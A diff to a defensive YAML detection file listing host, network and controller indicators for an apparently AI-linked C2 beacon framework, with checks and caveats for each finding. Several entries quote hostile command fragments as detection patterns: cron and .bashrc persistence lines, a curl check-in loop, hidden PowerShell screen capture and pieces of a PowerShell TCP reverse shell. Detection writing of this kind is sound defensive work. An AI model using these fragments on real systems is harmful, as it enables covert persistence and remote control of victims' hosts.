@@ -54,8 +54,8 @@ findings:
       - ProgramArguments
       - RunAtLoad
       - KeepAlive
-    check: Preserve the plist from the affected user's home directory. Compare its Label and first ProgramArguments entry with the image that wrote the file. Check for both boolean flags set to true and find any matching launchd child in the user's login session.
-    caveat: A name starting with com.apple conveys no signing information. Verify the referenced binary's signature and whether the job loaded.
+    check: Preserve the plist from the affected user's home directory. The task writes it directly with mode 0644 and never calls launchctl. Compare its Label and first ProgramArguments entry with the image that wrote the file. Check for RunAtLoad and KeepAlive both set to true, StandardOutPath and StandardErrorPath pointing to /dev/null, and any matching launchd child after the next login or a manual load.
+    caveat: A name starting with com.apple conveys no signing information. Writing the plist does not load the job immediately; verify the referenced binary's signature and whether launchd loaded it at a later login or manual load.
     match: { text: 'com.apple.systemupdate', source: internal/c2/payload_templates/beacon.go.tmpl#L1283 }
     sources:
       - internal/c2/payload_templates/beacon.go.tmpl#L1263-L1289
@@ -66,8 +66,8 @@ findings:
     also: [Command]
     scope: Target
     platform: Linux
-    indicators: ['@reboot', crontab, /var/spool/cron/crontabs/]
-    check: Review the account's crontab for a startup entry pointing to the suspected executable. On a Debian image, compare the account file in the cron spool with crontab process events and later job logs for that path.
+    indicators: ['@reboot', crontab, /var/spool/cron/crontabs/, '(crontab -l 2>/dev/null; echo', 'sort -u | crontab -']
+    check: Review the account's crontab for a startup entry pointing to the suspected executable. The task builds the entry with @reboot followed by the executable path and installs it through a pipeline containing crontab -l, echo and sort -u before crontab -. On a Debian image, compare the account file in the cron spool with crontab process events and later job logs for that path.
     caveat: The spool location varies by implementation. Debian cron ties this schedule to daemon startup, which can differ from the host boot time.
     match: { text: '@reboot', source: internal/c2/payload_templates/beacon.go.tmpl#L1242 }
     sources:
@@ -81,8 +81,8 @@ findings:
     also: [Command]
     scope: Target
     platform: Linux
-    indicators: ['~/.bashrc', nohup, '# cs']
-    check: Diff the user's .bashrc against a known copy. Inspect appended lines ending in the short comment and match any executable path to a subsequent Bash session and its descendants.
+    indicators: ['~/.bashrc', nohup, '# cs', '&>/dev/null &) # cs']
+    check: 'Diff the user''s .bashrc against a known copy. Inspect appended lines in the form (nohup <path> &>/dev/null &) # cs and match any executable path to a subsequent Bash session and its descendants.'
     caveat: The comment is weak evidence in isolation. Shell startup behavior varies, and this code reports success without checking the write result.
     match: { text: '# cs', source: internal/c2/payload_templates/beacon.go.tmpl#L1249 }
     sources:
@@ -107,8 +107,8 @@ findings:
     scope: Target
     platform: Cross-platform
     indicators: ['.cs_', '.exe', load_assembly, 'Sysmon 11', 'Sysmon 23', 'Sysmon 26']
-    check: In the process's temporary directory, look for a filename starting with .cs_ followed by a decimal nanosecond timestamp. Windows adds the .exe extension. Match the create event to a process start at that path and any later deletion by the same writer.
-    caveat: The task name alone cannot establish in-memory execution. The code attempts to run a file and schedules its removal even when execution fails.
+    check: In the process's temporary directory, look for a filename starting with .cs_ followed by a decimal nanosecond timestamp. Windows adds the .exe extension. The load_assembly task writes decoded bytes there with mode 0700, runs that path, and removes it on return. Match the create event to a process start at that path and any later deletion by the same image.
+    caveat: Despite its name, load_assembly writes and runs a temporary executable rather than loading the assembly in memory. The task name alone cannot establish execution, and removal is attempted even when execution fails.
     match: { text: 'load_assembly', source: internal/c2/types.go#L96 }
     sources:
       - internal/c2/payload_templates/beacon.go.tmpl#L1189-L1213
@@ -120,8 +120,8 @@ findings:
     also: [Command]
     scope: Target
     platform: Windows
-    indicators: [powershell.exe, -NonInteractive, CopyFromScreen, System.Drawing.Bitmap, System.Windows.Forms.Screen, Microsoft-Windows-PowerShell/Operational, '4104']
-    check: Where script block logging was enabled, review PowerShell event 4104 for the screen and bitmap classes alongside CopyFromScreen. Match the event to the powershell.exe process and its cmd.exe parent, then identify the process above that shell.
+    indicators: [CopyFromScreen, '-NonInteractive', '-WindowStyle Hidden', 'powershell -NoProfile -NonInteractive -WindowStyle Hidden -Command', System.Drawing.Bitmap, System.Windows.Forms.Screen, 'System.Drawing.Imaging.ImageFormat]::Png', Microsoft-Windows-PowerShell/Operational, '4104']
+    check: Where script block logging was enabled, review PowerShell event 4104 for the screen and bitmap classes alongside CopyFromScreen. The command line uses powershell -NoProfile -NonInteractive -WindowStyle Hidden -Command with an inline script that saves a PNG to a MemoryStream and emits base64. Match the event to the powershell.exe process and its cmd.exe parent, then identify the process above that shell.
     caveat: Screen sharing and support software can use the same APIs. A logged script block cannot establish that an image reached a remote system.
     match: { text: 'CopyFromScreen', source: internal/c2/payload_templates/beacon.go.tmpl#L962 }
     sources:
@@ -134,26 +134,26 @@ findings:
     also: [Command]
     scope: Target
     platform: Cross-platform
-    indicators: [/tmp/.cs_ss.png, screencapture, import, base64, /bin/sh]
-    check: Look for writes to /tmp/.cs_ss.png by screencapture on macOS or import on Linux. Check whether a sibling base64 process read that file, then trace both processes to their parent shell.
+    indicators: [/tmp/.cs_ss.png, 'screencapture -x /tmp/.cs_ss.png', 'import -window root /tmp/.cs_ss.png', 'rm -f /tmp/.cs_ss.png', /bin/sh]
+    check: Look for writes to /tmp/.cs_ss.png by screencapture -x on macOS or import -window root on Linux, followed by base64 of that path and rm -f in the same /bin/sh command. Check whether a sibling base64 process read the file, then trace the shell and its parent.
     caveat: The file can disappear during the same task. The tool names alone match routine image processing, and the Linux and macOS paths say nothing about Windows captures.
     match: { text: '/tmp/.cs_ss.png', source: internal/c2/payload_templates/beacon.go.tmpl#L958 }
     sources:
       - internal/c2/payload_templates/beacon.go.tmpl#L953-L960
       - internal/c2/payload_templates/beacon.go.tmpl#L713-L734
 
-  - title: Process inventory through a shell
-    kind: Process
-    also: [Command]
+  - title: Working-directory probe appended to shell tasks
+    kind: Command
     scope: Target
     platform: Cross-platform
-    indicators: [cmd.exe, tasklist.exe, /bin/sh, ps]
-    check: In process telemetry, find tasklist.exe under cmd.exe on Windows or ps under /bin/sh on Unix hosts. Identify the shell's parent by image and start time, then compare it with the process responsible for other activity on this host.
-    caveat: Administrators and inventory agents issue the same queries. An isolated tasklist or ps event cannot identify the framework.
-    match: { text: '/bin/sh', source: internal/c2/payload_templates/beacon.go.tmpl#L717 }
+    indicators: ['&& pwd', '&& cd']
+    check: On Unix hosts, the shell task appends && pwd to the operator's command before running it through /bin/sh -c; on Windows it appends && cd through cmd /c, which with no argument prints the current directory. The probe output is stripped from the task result and used to update the beacon's working directory. Look for process command lines ending in && pwd or && cd whose parent is the same non-shell image, especially after an unusual command; TCP reverse mode also sends cd with a quoted path followed by && pwd for a cd task.
+    caveat: Scripts and administrators sometimes append && pwd or && cd to print or change directories. The suffix alone does not prove this framework; use parent image, timing and other findings.
+    match: { text: '&& pwd', source: internal/c2/payload_templates/beacon.go.tmpl#L789 }
     sources:
-      - internal/c2/payload_templates/beacon.go.tmpl#L877-L890
       - internal/c2/payload_templates/beacon.go.tmpl#L713-L734
+      - internal/c2/payload_templates/beacon.go.tmpl#L777-L814
+      - internal/c2/listener_tcp.go#L357-L362
 
   - title: HTTP check-ins and task polls
     shortcut: HTTP check-ins
@@ -162,28 +162,125 @@ findings:
     platform: Cross-platform
     indicators:
       - X-Implant-Token
-      - User-Agent
       - 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
-    check: In outbound HTTP logs that retain headers, look for the full User-Agent ending at AppleWebKit/537.36 and the X-Implant-Token header name. Compare POST check-ins, GET polls and POST result messages from the same process to the same destination. Redact the token value.
-    caveat: The reviewed builder supplies a fixed User-Agent with no override in its input fields. The Windows text cannot identify the host OS. A proxy that truncates long headers can make an ordinary browser string look similar.
-    match: { text: 'User-Agent', source: internal/c2/payload_templates/beacon.go.tmpl#L510 }
+      - /check_in
+      - '/tasks?session_id='
+      - /result
+      - /file/
+      - /ws
+      - application/octet-stream
+    check: In outbound HTTP logs that retain headers, look for the full User-Agent ending at AppleWebKit/537.36 and the X-Implant-Token header on POST /check_in, GET /tasks?session_id=..., POST /result and GET /file/<id>. A websocket listener defaults to /ws and sends the same header at upgrade. Compare requests from one process to one destination; encrypted responses use Content-Type application/octet-stream, while failed token checks return an HTML 404. Redact the token value. Server-side, the token may also arrive in a Cookie header when a Malleable Profile is used; the server also registers /upload by default even though this template's beacon does not call it.
+    caveat: The reviewed builder supplies a fixed User-Agent with no override in its input fields; custom templates or other clients can change it, and the Windows text does not identify the host OS. Beacon paths and the websocket path are listener settings, so deployments can move them from the defaults. A proxy that truncates long headers can make an ordinary browser string look similar, and plaintext curl clients are also accepted.
+    match: { text: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36', source: internal/c2/payload_builder.go#L136 }
     sources:
       - internal/c2/payload_builder.go#L18-L29
-      - internal/c2/payload_builder.go#L136-L137
-      - internal/c2/payload_templates/beacon.go.tmpl#L63-L64
+      - internal/c2/payload_builder.go#L122-L137
+      - internal/c2/payload_templates/beacon.go.tmpl#L51-L68
+      - internal/c2/payload_templates/beacon.go.tmpl#L360-L369
       - internal/c2/payload_templates/beacon.go.tmpl#L509-L511
       - internal/c2/payload_templates/beacon.go.tmpl#L535-L539
       - internal/c2/payload_templates/beacon.go.tmpl#L565-L573
+      - internal/c2/types.go#L148-L164
+      - internal/c2/listener_http.go#L161-L191
+      - internal/c2/listener_http.go#L400-L418
+      - internal/c2/listener_websocket.go#L73-L81
 
-  - title: Task history matched to a session
-    kind: Log
+  - title: Controller C2 storage tree and database
+    kind: File
     scope: Controller
     platform: Cross-platform
-    indicators: [c2_tasks, c2_sessions, session_id, task_type, approval_status, completed_at, implant_uuid, conversation_id]
-    check: In a recovered controller database, match c2_tasks.session_id to c2_sessions.id. Compare task type, approval, status, send and completion times with endpoint changes. Check whether the task has a conversation ID before trying to reconstruct an AI interaction.
-    caveat: The session row can change on a later check-in with the same implant UUID. Its current process information may differ from the process that handled an earlier task.
-    match: { text: 'implant_uuid', source: internal/database/c2.go#L401 }
+    indicators:
+      - data/conversations.db
+      - tmp/c2
+      - tmp/c2/results
+      - tmp/c2/uploads
+      - tmp/c2/downstream
+      - tmp/c2/payloads
+      - c2_listeners
+      - c2_sessions
+      - c2_tasks
+      - c2_profiles
+    check: On the controller host, preserve the SQLite database at data/conversations.db or the configured database.path, then inspect c2_listeners, c2_sessions, c2_tasks, c2_files, c2_events and c2_profiles. Beacon sessions use an implant_uuid formatted as hostname, MAC without colons and PID joined by hyphens; plaintext check-ins without a uuid get a curl_ identifier based on remote IP and listener ID; metadata_json records a transport such as http_beacon or tcp_beacon. Under tmp/c2, inspect results/<task_id><suffix> for screenshots and downloads, uploads/<task_id>.bin and downstream/<task_id>.bin for transferred files, and payloads for built beacon binaries. Match task IDs across rows, files and endpoint events.
+    caveat: The database path and storage root can be overridden by configuration or the launcher, though this revision passes tmp/c2 when starting the manager. Files and rows can be deleted, and a copied database may not reflect later tasks.
+    match: { text: 'tmp/c2', source: internal/app/c2_lifecycle.go#L24 }
     sources:
+      - internal/app/c2_lifecycle.go#L14-L29
+      - internal/app/app.go#L94-L105
+      - internal/c2/manager.go#L76-L90
+      - internal/c2/manager.go#L740-L783
+      - internal/c2/listener_http.go#L336-L386
+      - internal/c2/payload_builder.go#L38-L46
+      - internal/c2/payload_builder.go#L145-L184
+      - internal/c2/payload_templates/beacon.go.tmpl#L393-L398
       - internal/database/c2.go#L401-L422
-      - internal/database/c2.go#L938-L943
-      - internal/c2/types.go#L62-L72
+      - internal/database/database.go#L531-L660
+
+  - title: TCP beacon handshake CSB1
+    kind: Network
+    scope: Target
+    platform: Cross-platform
+    indicators: [CSB1, tcp_beacon, tcp_reverse, '__C2_DONE_']
+    check: In raw TCP or Zeek connection logs, look for a client that sends the ASCII bytes CSB1 as the first four bytes, followed by 4-byte big-endian length-prefixed base64 frames. Client request frames are AES-256-GCM encrypted JSON with ops such as check_in, tasks, result, upload and file plus the implant token. If allow_legacy_shell is enabled on a tcp_reverse listener, the server instead sends raw shell commands followed by echo __C2_DONE_<task_id>__ on the same stream. Correlate the destination host and port with process network telemetry.
+    caveat: CSB1 is only four ASCII bytes and could occur in unrelated binary protocols; encrypted frame contents are opaque without the listener key. Legacy shell mode is off by default, so a raw reverse shell with the marker appears only when an operator enabled it.
+    match: { text: 'CSB1', source: internal/c2/payload_templates/beacon.go.tmpl#L165 }
+    sources:
+      - internal/c2/payload_templates/beacon.go.tmpl#L156-L185
+      - internal/c2/tcp_beacon_server.go#L23-L35
+      - internal/c2/listener_tcp.go#L124-L148
+      - internal/c2/listener_tcp.go#L288-L295
+      - internal/c2/payload_builder.go#L108-L120
+
+  - title: Curl beacon one-liner
+    kind: Command
+    scope: Target
+    platform: Cross-platform
+    indicators: ['curl -fsSk', 'X-Implant-Token: %s', 'X-Implant-Token:', '$URL/check_in', '$URL/tasks?session_id=$SID', 'hostname -I 2>/dev/null|awk']
+    check: 'Look in process command lines and shell histories for a bash -c loop that sets H="X-Implant-Token: ..." and URL, gathers hostname, whoami, uname and hostname -I, then runs curl -fsSk -H "$H" -H "Content-Type: application/json" -X POST "$URL/check_in" and GET "$URL/tasks?session_id=$SID" before sleep 5. The listener accepts this plaintext JSON check-in without AES-GCM and assigns an implant_uuid starting curl_<ip>_ when uuid is omitted; match that synthetic UUID in controller sessions to the client address and proxy logs. Redact the token.'
+    caveat: The one-liner is generated only for http_beacon, https_beacon or websocket listeners when the operator requests the curl form. The URL, token and check-in path vary; bash, curl and sleep 5 are not unique to this tool, though the combined loop and token variable are distinctive. The synthetic UUID depends on the remote IP and listener ID.
+    match: { text: 'curl -fsSk', source: internal/c2/payload_oneliner.go#L194 }
+    sources:
+      - internal/c2/payload_oneliner.go#L175-L202
+      - internal/c2/listener_http.go#L176-L191
+      - internal/c2/listener_http.go#L199-L207
+      - internal/c2/listener_http.go#L400-L411
+
+  - title: PowerShell TCP reverse-shell one-liner
+    kind: Command
+    scope: Target
+    platform: Windows
+    indicators: ['powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand', System.Net.Sockets.TcpClient, System.Text.ASCIIEncoding, '0..65535|%{0}', "PS '+(pwd).Path+'> '", 'iex $d 2>&1|Out-String']
+    check: On Windows, look for powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand with a long base64 argument; the argument is UTF-16LE encoded. Decode it or inspect PowerShell event 4104 for the script using System.Net.Sockets.TcpClient, a byte buffer initialized by 0..65535|%{0}, System.Text.ASCIIEncoding, iex, and a prompt built as PS plus the current path. The script sends a raw shell over a TCP socket and is generated for tcp_reverse listeners; correlate the process with an outbound TCP connection to the listener port.
+    caveat: Encoded PowerShell commands and TCP reverse shells are widely used outside this framework. The script is only offered when the tcp_reverse listener has allow_legacy_shell enabled and an operator generates a PowerShell one-liner; hosts lacking PowerShell or 4104 logging may leave no script evidence. The host and port are operator supplied.
+    match: { text: 'powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand', source: internal/c2/payload_oneliner.go#L171 }
+    sources:
+      - internal/c2/payload_oneliner.go#L162-L173
+      - internal/c2/payload_oneliner.go#L85-L100
+      - internal/c2/payload_encoding.go#L13-L25
+      - internal/c2/listener_tcp.go#L124-L160
+
+  - title: Loopback SOCKS5 proxy and port forwarding
+    kind: Network
+    scope: Target
+    platform: Cross-platform
+    indicators: ['SOCKS5 proxy started on 127.0.0.1:', 'port forward 127.0.0.1:', socks_start, port_fwd, '127.0.0.1:1080']
+    check: On endpoint socket telemetry, look for the beacon process or its child listening on a loopback address. The socks_start task binds 127.0.0.1:<port>, defaulting to 1080, and the port_fwd task binds 127.0.0.1:<local_port> and dials remote_host:remote_port; both accept TCP connections and create outbound flows from the beacon process. The task result strings stored by the controller read SOCKS5 proxy started on 127.0.0.1:<port> or port forward 127.0.0.1:<local> -> <host>:<port> started. Match the listening PID to the process image and its persistent check-in traffic.
+    caveat: Loopback listeners do not appear in perimeter flow logs, and many legitimate tools bind 127.0.0.1:1080 or other high loopback ports. Attribution needs the owning process and context; the socket may close when the task stops or the beacon exits.
+    match: { text: 'SOCKS5 proxy started on 127.0.0.1:', source: internal/c2/payload_templates/beacon.go.tmpl#L1092 }
+    sources:
+      - internal/c2/payload_templates/beacon.go.tmpl#L995-L1103
+      - internal/c2/types.go#L93-L97
+
+  - title: Stripped beacon binary with embedded strings
+    kind: File
+    scope: Target
+    platform: Cross-platform
+    indicators: [X-Implant-Token, CSB1, 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36', '-s -w -buildid=', '-H windowsgui', beacon_windows_amd64_p_]
+    check: For a suspected Go beacon binary on disk, run strings or YARA and inspect build metadata. The builder compiles with -ldflags "-s -w -buildid=" (Windows adds -H windowsgui), -trimpath and CGO_ENABLED=0, so symbol tables and DWARF are stripped and the build ID is empty. String literals from the template remain visible, including X-Implant-Token, CSB1, the fixed Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 user agent, and the persistence commands. Default output names on the controller follow beacon_<os>_<arch>_p_<14 hex>[.exe] under tmp/c2/payloads.
+    caveat: The output name can be customized and the binary can be renamed or repacked; an operator could also modify the template. Stripped Go binaries with no build ID are not unique, so require multiple markers such as X-Implant-Token and CSB1 rather than one generic string.
+    match: { text: 'X-Implant-Token', source: internal/c2/payload_templates/beacon.go.tmpl#L511 }
+    sources:
+      - internal/c2/payload_templates/beacon.go.tmpl#L165-L165
+      - internal/c2/payload_templates/beacon.go.tmpl#L509-L511
+      - internal/c2/payload_templates/beacon.go.tmpl#L1292-L1307
+      - internal/c2/payload_builder.go#L38-L46
+      - internal/c2/payload_builder.go#L175-L204
